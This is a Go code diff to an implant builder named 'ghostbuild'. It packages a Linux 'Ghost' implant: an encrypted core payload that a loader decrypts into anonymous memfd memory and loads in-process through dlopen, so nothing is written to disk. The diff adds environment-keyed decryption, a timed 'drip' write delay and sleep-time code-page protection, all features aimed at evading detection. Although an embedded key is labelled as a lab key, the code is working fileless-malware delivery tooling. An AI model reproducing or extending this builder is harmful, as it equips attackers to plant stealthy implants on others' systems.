@@ -19,14 +19,16 @@ import (
 	"crypto/rand"
 	"crypto/sha256"
 	"encoding/binary"
-	"encoding/hex"
 	"errors"
 	"fmt"
 	"os"
 	"os/exec"
 	"path/filepath"
 	"regexp"
+	"runtime"
 	"strings"
+
+	"golang.org/x/crypto/chacha20poly1305"
 )
 
 const (
@@ -44,6 +46,9 @@ const (
 	maxCoreSize       = 192 << 20
 	maxPackageSize    = 256 << 20
 	stage1MachineFlag = "-Wl,-e,stage1_entry"
+	// flagLinuxShared marks the Linux package layout (XChaCha20-Poly1305
+	// sealed core; loader config precedes the sealed core).
+	flagLinuxShared = uint32(1)
 	// MaxDripDelayMs bounds the optional Stage-1 inter-chunk write pause.
 	MaxDripDelayMs = 1000
 	dripChunkBytes = 64 << 10
@@ -419,33 +424,71 @@ func stage1DripFlags(delayMs uint32) []string {
 	}
 }
 
+// sealLinuxLayer seals the Linux Ghost core with XChaCha20-Poly1305
+// (24-byte nonce || ciphertext || 16-byte tag). The image is authenticated
+// before decryption and only ever written into anonymous memfd storage.
+func sealLinuxLayer(key, plaintext []byte, aad string) ([]byte, error) {
+	aead, err := chacha20poly1305.NewX(key)
+	if err != nil {
+		return nil, err
+	}
+	nonce := make([]byte, aead.NonceSize())
+	if _, err := rand.Read(nonce); err != nil {
+		return nil, err
+	}
+	sealed := aead.Seal(nil, nonce, plaintext, []byte(aad))
+	out := make([]byte, 0, len(nonce)+len(sealed))
+	out = append(out, nonce...)
+	out = append(out, sealed...)
+	return out, nil
+}
+
 // buildLinuxPackage assembles the Linux Ghost package:
-// [header][sealed core ELF]. Stage-1 is absent because the Linux loader
-// decrypts and stages the core ELF into a memfd directly.
-func buildLinuxPackage(coreBytes, master []byte) ([]byte, error) {
+// [header][loader config][sealed core ELF]. Stage-1 is absent because the
+// Linux Stage-0 loader decrypts the core and maps it into its own process via
+// memfd + dlopen (or execs the memfd for legacy ET_EXEC cores).
+//
+// Loader config layout: [mode u8][payload]. mode 0 embeds the 32-byte lab
+// master key (never the env bind value); mode 1 stores the env binding name
+// only and derives the master from the runtime environment.
+func buildLinuxPackage(coreBytes, master []byte, envName string, envBound bool) ([]byte, error) {
+	var cfg []byte
+	if envBound {
+		if envName == "" || len(envName) > 255 {
+			return nil, errors.New("ghostbuild: invalid Linux loader env bind name")
+		}
+		cfg = append([]byte{1}, []byte(envName)...)
+	} else {
+		if len(master) != 32 {
+			return nil, errors.New("ghostbuild: Linux loader master key must be 32 bytes")
+		}
+		cfg = append([]byte{0}, master...)
+	}
 	k2 := DeriveKey(master, coreKeyLabel)
-	sealedCore, err := sealLayer(k2, coreBytes, aadCore)
+	sealedCore, err := sealLinuxLayer(k2, coreBytes, aadCore)
 	if err != nil {
 		return nil, err
 	}
 	if len(sealedCore) > maxCoreSize {
 		return nil, fmt.Errorf("ghostbuild: sealed core too large (%d bytes)", len(sealedCore))
 	}
+	coreOff := uint64(headerSize + len(cfg))
 	var hdr bytes.Buffer
 	hdr.WriteString(pkgMagic)
 	writeU32(&hdr, pkgVersion)
-	writeU32(&hdr, 1) // flags: Linux memfd package
+	writeU32(&hdr, flagLinuxShared)
 	writeU64(&hdr, 0) // stage1_off (unused)
 	writeU64(&hdr, 0) // stage1_len (unused)
-	writeU64(&hdr, headerSize)
+	writeU64(&hdr, coreOff)
 	writeU64(&hdr, uint64(len(sealedCore)))
-	writeU32(&hdr, 0)
+	writeU32(&hdr, uint32(len(cfg)))
 	writeU32(&hdr, 0)
 	if hdr.Len() != headerSize {
 		return nil, fmt.Errorf("ghostbuild: internal header size %d != %d", hdr.Len(), headerSize)
 	}
-	out := make([]byte, 0, headerSize+len(sealedCore))
+	out := make([]byte, 0, int(coreOff)+len(sealedCore))
 	out = append(out, hdr.Bytes()...)
+	out = append(out, cfg...)
 	out = append(out, sealedCore...)
 	if len(out) > maxPackageSize {
 		return nil, fmt.Errorf("ghostbuild: package too large (%d bytes)", len(out))
@@ -476,17 +519,21 @@ func linuxLoaderEnv() []string {
 		}
 		out = append(out, kv)
 	}
-	return append(out, "GOOS=linux", "GOARCH=amd64", "CGO_ENABLED=0", "GOTOOLCHAIN=local")
+	return append(out, "GOOS=linux", "GOARCH=amd64", "CGO_ENABLED=1", "GOTOOLCHAIN=local")
 }
 
 // BuildLinux builds the pure-memory Linux Ghost wrapper: a Go ELF Stage-0
 // loader with an appended sealed Rust core ELF. At runtime the loader derives
-// the key (embedded lab key or environment binding), decrypts the core, writes
-// it into memfd_create anonymous memory and executes it via /proc/self/fd/N;
-// no temporary file is written to disk.
+// the key (embedded lab key or environment binding), decrypts the core into a
+// sealed memfd, and loads an ET_DYN shared core in-process via dlopen +
+// ghost_entry (falling back to exec via /proc/self/fd/N for legacy ET_EXEC
+// cores). No temporary file is written to disk.
 func BuildLinux(ctx context.Context, opts Options) (*Result, error) {
 	if ctx == nil {
 		ctx = context.Background()
+	}
+	if runtime.GOOS != "linux" || runtime.GOARCH != "amd64" {
+		return nil, fmt.Errorf("ghostbuild: BuildLinux requires a linux/amd64 host with cgo (host is %s/%s)", runtime.GOOS, runtime.GOARCH)
 	}
 	if strings.TrimSpace(opts.CorePath) == "" || strings.TrimSpace(opts.OutputPath) == "" {
 		return nil, errors.New("ghostbuild: CorePath and OutputPath are required")
@@ -511,7 +558,7 @@ func BuildLinux(ctx context.Context, opts Options) (*Result, error) {
 		return nil, fmt.Errorf("ghostbuild: read core: %w", err)
 	}
 	if len(coreBytes) < 64 || coreBytes[0] != 0x7f || coreBytes[1] != 'E' || coreBytes[2] != 'L' || coreBytes[3] != 'F' {
-		return nil, errors.New("ghostbuild: core is not a Linux ELF executable")
+		return nil, errors.New("ghostbuild: core is not a Linux ELF image")
 	}
 	if len(coreBytes) > maxCoreSize {
 		return nil, fmt.Errorf("ghostbuild: core too large (%d bytes)", len(coreBytes))
@@ -546,10 +593,9 @@ func BuildLinux(ctx context.Context, opts Options) (*Result, error) {
 	}
 	defer os.RemoveAll(workDir)
 	loaderOut := filepath.Join(workDir, "loader")
-	ldflags := fmt.Sprintf("-s -w -X main.envBindName=%s -X main.dripDelayMs=%d", envName, opts.DripDelayMs)
-	if !envBound {
-		ldflags += " -X main.embeddedMasterKeyHex=" + hex.EncodeToString(master)
-	}
+	// cgo exports csGhostLoaderTextSleep so the in-process core can hand off
+	// deep-sleep code-page protection to the Go loader.
+	ldflags := fmt.Sprintf("-s -w -X main.dripDelayMs=%d -linkmode=external -extldflags=-Wl,--export-dynamic", opts.DripDelayMs)
 	cmd := exec.CommandContext(ctx, goBin, "build", "-trimpath", "-ldflags", ldflags, "-o", loaderOut, "./implant/ghost/loader-linux")
 	cmd.Dir = root
 	cmd.Env = linuxLoaderEnv()
@@ -570,7 +616,7 @@ func BuildLinux(ctx context.Context, opts Options) (*Result, error) {
 	if len(loaderBytes) < 64 || loaderBytes[0] != 0x7f || loaderBytes[1] != 'E' || loaderBytes[2] != 'L' || loaderBytes[3] != 'F' {
 		return nil, errors.New("ghostbuild: Linux loader compiler produced a non-ELF output")
 	}
-	pkg, err := buildLinuxPackage(coreBytes, master)
+	pkg, err := buildLinuxPackage(coreBytes, master, envName, envBound)
 	if err != nil {
 		return nil, err
 	}
